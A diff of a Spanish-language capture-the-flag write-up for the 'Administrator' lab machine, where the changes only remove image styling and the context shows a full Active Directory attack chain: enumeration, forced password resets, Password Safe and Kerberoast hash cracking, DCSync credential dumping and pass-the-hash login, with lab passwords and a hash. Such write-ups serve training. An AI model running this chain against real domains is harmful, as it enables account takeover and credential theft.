@@ -40,17 +40,17 @@ Realizamos un escaneo de los puertos, encontrando varios puertos abiertos que no
 nmap -p- --open -sS --min-rate 5000 -n -Pn 10.129.1.102 -oG allPorts
 ```
 
-<img alt="Captura de Administrator Machine: Enumeración Nmap" width="274" height="445" decoding="async" src="/images/Pasted image 20260306133722.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración Nmap" width="274" height="445" decoding="async" src="/images/Pasted image 20260306133722.png">
 
 Escaneando los servicios y las versiones que corren en los puertos encontrados anteriormente, tenemos lo siguiente
 
 En el resultado del escaneo, podemos ver que se encuentra el servicio `FTP` abierto, además podemos ver el nombre de dominio `administrator.htb`
 
-<img alt="Captura de Administrator Machine: Enumeración Nmap" width="1065" height="669" loading="lazy" decoding="async" src="/images/Pasted image 20260306134056.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración Nmap" width="1065" height="669" loading="lazy" decoding="async" src="/images/Pasted image 20260306134056.png">
 
 Procederemos a agregarlo a nuestro `/etc/hosts`
 
-<img alt="Captura de Administrator Machine: Enumeración Nmap" width="407" height="57" loading="lazy" decoding="async" src="/images/Pasted image 20260306134729.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración Nmap" width="407" height="57" loading="lazy" decoding="async" src="/images/Pasted image 20260306134729.png">
 
 # Enumeración SMB
 
@@ -62,7 +62,7 @@ netexec smb administrator.htb -u 'Olivia' -p 'ichliebedich'
 
 y tenemos como resultado que el dominio acepta las credenciales
 
-<img alt="Captura de Administrator Machine: Enumeración SMB" width="1268" height="85" loading="lazy" decoding="async" src="/images/Pasted image 20260306135315.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración SMB" width="1268" height="85" loading="lazy" decoding="async" src="/images/Pasted image 20260306135315.png">
 
 Ahora revisamos si nuestro usuario tiene acceso a algún recurso compartido por `SMB`.
 
@@ -72,7 +72,7 @@ netexec smb administrator.htb -u 'Olivia' -p 'ichliebedich' --shares
 
 Encontrando que tenemos acceso de lectura en `IPC$`, `NETLOGON` y `SYSVOL`
 
-<img alt="Captura de Administrator Machine: Enumeración SMB" width="1270" height="214" loading="lazy" decoding="async" src="/images/Pasted image 20260306135429.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración SMB" width="1270" height="214" loading="lazy" decoding="async" src="/images/Pasted image 20260306135429.png">
 
 Dentro de estos directorios no encontramos nada interesante
 
@@ -86,7 +86,7 @@ ldapsearch -x -H ldap://10.129.1.102 -D 'administrator\Olivia' -w 'ichliebedich'
 
 Encontrando que en el dominio existen los siguientes usuarios
 
-<img alt="Captura de Administrator Machine: Enumeración LDAP" width="1131" height="162" loading="lazy" decoding="async" src="/images/Pasted image 20260306140126.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración LDAP" width="1131" height="162" loading="lazy" decoding="async" src="/images/Pasted image 20260306140126.png">
 
 Para quedarnos solo con los usuarios y guardarlo en un archivo de texto tenemos el siguiente comando
 
@@ -106,15 +106,15 @@ Como tenemos credenciales de un usuario válido en el dominio, utilizaremos `blo
 bloodhound-python -u 'Olivia' -p 'ichliebedich' -d administrator.htb -ns 10.129.1.193 -c All --zip
 ```
 
-<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1385" height="361" loading="lazy" decoding="async" src="/images/Pasted image 20260306231735.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1385" height="361" loading="lazy" decoding="async" src="/images/Pasted image 20260306231735.png">
 
 Al utilizar por primera vez el comando, nos mostrará que intenta hacer resolución de dominio a `dc.administrator.htb`,  por tanto deberemos agregar ese subdominio a nuestro `/etc/host`
 
-<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="449" height="65" loading="lazy" decoding="async" src="/images/Pasted image 20260306231746.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="449" height="65" loading="lazy" decoding="async" src="/images/Pasted image 20260306231746.png">
 
 y posteriormente al volver a utilizar el comando anterior, nos mostrará un error por el desfase horario entre nuestra máquina atacante y el AD
 
-<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1135" height="354" loading="lazy" decoding="async" src="/images/Pasted image 20260306231839.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1135" height="354" loading="lazy" decoding="async" src="/images/Pasted image 20260306231839.png">
 
 Para solucionar esto utilizaremos `faketime` y  `ntpdate` de la siguiente forma
 
@@ -124,7 +124,7 @@ faketime "$(ntpdate -q 10.129.1.193 | cut -d ' ' -f 1,2)" bloodhound-python -u '
 
 Así obtenemos nuestro archivo `.zip` que deberemos cargar en `Bloodhound`
 
-<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1302" height="442" loading="lazy" decoding="async" src="/images/Pasted image 20260306232034.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1302" height="442" loading="lazy" decoding="async" src="/images/Pasted image 20260306232034.png">
 
 ## Preparar docker con Bloodhound
 
@@ -144,7 +144,7 @@ docker-compose up -d
 
 Posteriormente accedemos desde nuestro navegador a `localhost:8080` y se nos abrirá la interaz de `Bloodhound`
 
-<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1110" height="851" loading="lazy" decoding="async" src="/images/Pasted image 20260306232542.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1110" height="851" loading="lazy" decoding="async" src="/images/Pasted image 20260306232542.png">
 
 En el apartado de correo pondremos `admin`, y para obtener la contraseña habrá que leer los logs de nuestro contenedor con el siguiente comando
 
@@ -152,15 +152,15 @@ En el apartado de correo pondremos `admin`, y para obtener la contraseña habrá
 docker-compose logs
 ```
 
-<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1003" height="327" loading="lazy" decoding="async" src="/images/Pasted image 20260306232632.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1003" height="327" loading="lazy" decoding="async" src="/images/Pasted image 20260306232632.png">
 
 En este apartado deberemos subir el `.zip` que obtuvimos anteriormente
 
-<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="726" height="767" loading="lazy" decoding="async" src="/images/Pasted image 20260306232728.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="726" height="767" loading="lazy" decoding="async" src="/images/Pasted image 20260306232728.png">
 
 y luego vamos a `Administration`, y esperamos hasta que aparezca `Complete`
 
-<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1376" height="488" loading="lazy" decoding="async" src="/images/Pasted image 20260306232824.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1376" height="488" loading="lazy" decoding="async" src="/images/Pasted image 20260306232824.png">
 
 # Movimiento lateral via Bloodhound
 
@@ -168,7 +168,7 @@ Como bien sabemos, tenemos las credenciales del usuario `Olivia` por tanto verem
 
 Vemos que `Olivia` tiene permisos `GenericAll` sobre `Michael`, lo que permite control total sobre este usuario
 
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1178" height="325" loading="lazy" decoding="async" src="/images/Pasted image 20260307013418.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1178" height="325" loading="lazy" decoding="async" src="/images/Pasted image 20260307013418.png">
 
 Lo que haremos será restablecer la contraseña de `Michael` a `newP@ssword2022` de la siguiente forma
 
@@ -178,7 +178,7 @@ net rpc password "Michael" "newP@ssword2022" -U "administrator.htb"/"Olivia"%"ic
 
 Vemos que no nos aparece ningún mensaje
 
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="957" height="52" loading="lazy" decoding="async" src="/images/Pasted image 20260307013601.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="957" height="52" loading="lazy" decoding="async" src="/images/Pasted image 20260307013601.png">
 
 Para comprobar si el cambio de contraseña se realizó correctamente, podemos aprovecharnos del protocolo SMB con `netexec`, de la siguiente forma
 
@@ -188,7 +188,7 @@ netexec smb administrator.htb -u 'Michael' -p 'newP@ssword2022'
 
 y vemos que la contraseña de `Michael` se cambió exitosamente
 
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1272" height="84" loading="lazy" decoding="async" src="/images/Pasted image 20260307013711.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1272" height="84" loading="lazy" decoding="async" src="/images/Pasted image 20260307013711.png">
 
 Viendo los permisos de `Michael`, vemos que tiene permisos `ForceChangePassword` sobre `Benjamin`, por lo tanto podemos cambiar la contraseña de `Benjamin` al igual como lo hicimos con `Michael`
 
@@ -198,15 +198,15 @@ net rpc password "Benjamin" "newP@ssword2022" -U "administrator.htb"/"Michael"%"
 
 y vemos que se ha cambiado correctamente
 
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1274" height="126" loading="lazy" decoding="async" src="/images/Pasted image 20260307014029.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1274" height="126" loading="lazy" decoding="async" src="/images/Pasted image 20260307014029.png">
 
 En cuanto al usuario `Benjamin`, no tiene permisos sobre ningún otro usuario, pero este es miembro del grupo `SHARE MODERATORS`
 
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1117" height="256" loading="lazy" decoding="async" src="/images/Pasted image 20260307014123.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1117" height="256" loading="lazy" decoding="async" src="/images/Pasted image 20260307014123.png">
 
 Probaremos ver si tiene acceso a algún recurso compartido extra por `SMB`, a lo cual no vemos nada adicional a lo que podíamos ver con los demás usuarios
 
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1284" height="216" loading="lazy" decoding="async" src="/images/Pasted image 20260307014234.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1284" height="216" loading="lazy" decoding="async" src="/images/Pasted image 20260307014234.png">
 
 Entonces iniciaremos sesión por el protocolo `FTP` para ver si hay algo interesante con sus credenciales
 
@@ -216,7 +216,7 @@ ftp administrator.htb
 
 Y encontramos un archivo llamado `Backup.psafe3`
 
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="437" height="328" loading="lazy" decoding="async" src="/images/Pasted image 20260307014405.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="437" height="328" loading="lazy" decoding="async" src="/images/Pasted image 20260307014405.png">
 
 # Fuerza bruta a Password safe
 
@@ -224,7 +224,7 @@ Buscando información sobre el archivo `.psafe3`, este es una base de datos de `
 
 Si hacemos un `file`, nos dice lo mismo
 
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="416" height="68" loading="lazy" decoding="async" src="/images/Pasted image 20260307014742.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="416" height="68" loading="lazy" decoding="async" src="/images/Pasted image 20260307014742.png">
 
 Por tanto utilizaremos la herramienta `pwsafe2john` para obtener el hash y posteriormente poder crackearlo con  `john`
 
@@ -240,7 +240,7 @@ john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
 
 Encontrando la contraseña del gestor `tekieromucho`
 
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="765" height="240" loading="lazy" decoding="async" src="/images/Pasted image 20260307014929.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="765" height="240" loading="lazy" decoding="async" src="/images/Pasted image 20260307014929.png">
 
 Abrimos el archivo con el siguiente comando
 
@@ -250,27 +250,27 @@ pwsafe Backup.psafe3
 
 Y utilizamos la contraseña obtenida con el ataque de fuerza bruta
 
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="710" height="490" loading="lazy" decoding="async" src="/images/Pasted image 20260307015014.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="710" height="490" loading="lazy" decoding="async" src="/images/Pasted image 20260307015014.png">
 
 Encontramos las contraseñas de tres usuarios, que sabemos que forman parte del dominio.
 
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="405" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015039.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="405" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015039.png">
 
 Viendo por los permisos que tiene cada usuario, el más relevante es `Emily`, ya que tiene permisos `GenericWrite` sobre `Ethan`
 
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="799" height="159" loading="lazy" decoding="async" src="/images/Pasted image 20260307015215.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="799" height="159" loading="lazy" decoding="async" src="/images/Pasted image 20260307015215.png">
 
 Por tanto tomamos su contraseña `UXLCI5iETUsIBoFVTj8yQFKoHjXmb`
 
 y tenemos lo siguiente
 
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="415" height="81" loading="lazy" decoding="async" src="/images/Pasted image 20260307015248.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="415" height="81" loading="lazy" decoding="async" src="/images/Pasted image 20260307015248.png">
 
 # Kerberoast attack
 
 Como tenemos las credenciales de `Emily`, podemos hacer un Targeted kerberoast attack hacia `Ethan`, como dice en `Bloodhound` 
 
-<img alt="Captura de Administrator Machine: Kerberoast attack" width="387" height="324" loading="lazy" decoding="async" src="/images/Pasted image 20260307015724.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Kerberoast attack" width="387" height="324" loading="lazy" decoding="async" src="/images/Pasted image 20260307015724.png">
 
 Para ello descargaremos el siguiente script `targetedKerberoast.py` de https://github.com/ShutdownRepo/targetedKerberoast
 
@@ -286,7 +286,7 @@ faketime "$(ntpdate -q 10.129.1.193 | cut -d ' ' -f 1,2)" python3 targetedKerber
 
 y obtenemos el TGS de ethan, que podemos crackearlo de  forma offline con `john`
 
-<img alt="Captura de Administrator Machine: Kerberoast attack" width="1897" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015910.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Kerberoast attack" width="1897" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015910.png">
 
 creamos un archivo con el contenido obtenido, y procedemos a crackearlo con `john`
 
@@ -296,13 +296,13 @@ john ethan-hash --wordlist=/usr/share/wordlists/rockyou.txt
 
 Obteniendo la contraseña de `Ethan : limpbizkit` 
 
-<img alt="Captura de Administrator Machine: Kerberoast attack" width="807" height="174" loading="lazy" decoding="async" src="/images/Pasted image 20260307020047.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Kerberoast attack" width="807" height="174" loading="lazy" decoding="async" src="/images/Pasted image 20260307020047.png">
 
 # Escalada de privilegios via DCSync
 
 Ahora como `Ethan` tenemos los siguiente permisos
 
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1043" height="322" loading="lazy" decoding="async" src="/images/Pasted image 20260307020113.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1043" height="322" loading="lazy" decoding="async" src="/images/Pasted image 20260307020113.png">
 
 Los permisos críticos son `GetChanges`, `GetChangesAll` y `GetChangesInFilteredSet`. Tener ambos nos permite realizar un `DCSync`, lo que nos dará acceso a los hashes NTLM de los usuarios del dominio > lo que nos permitirá autenticarnos en la red mediante la técnica `Pass-the-Hash`.
 
@@ -314,7 +314,7 @@ impacket-secretsdump 'administrator.htb'/'Ethan':'limpbizkit'@'dc.administrator.
 
 Con esto obtenemos el hash NTLM de todos los usuarios
 
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="826" height="186" loading="lazy" decoding="async" src="/images/Pasted image 20260307021021.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="826" height="186" loading="lazy" decoding="async" src="/images/Pasted image 20260307021021.png">
 
 Ahora con el hash NTLM de `administrator` podemos hacer PASS-THE-HASH
 
@@ -324,8 +324,8 @@ evil-winrm -i 10.129.1.193 -u Administrator -H 3dc553ce4b9fd20bd016e098d2d2fd2e
 
 y nos conectamos a la máquina víctima como `administrator`
 
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1055" height="221" loading="lazy" decoding="async" src="/images/Pasted image 20260307021146.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1055" height="221" loading="lazy" decoding="async" src="/images/Pasted image 20260307021146.png">
 
 Ahora podemos obtener la flag de `user.txt` y de `root.txt`
 
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="746" height="82" loading="lazy" decoding="async" src="/images/Pasted image 20260307021356.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="746" height="82" loading="lazy" decoding="async" src="/images/Pasted image 20260307021356.png">
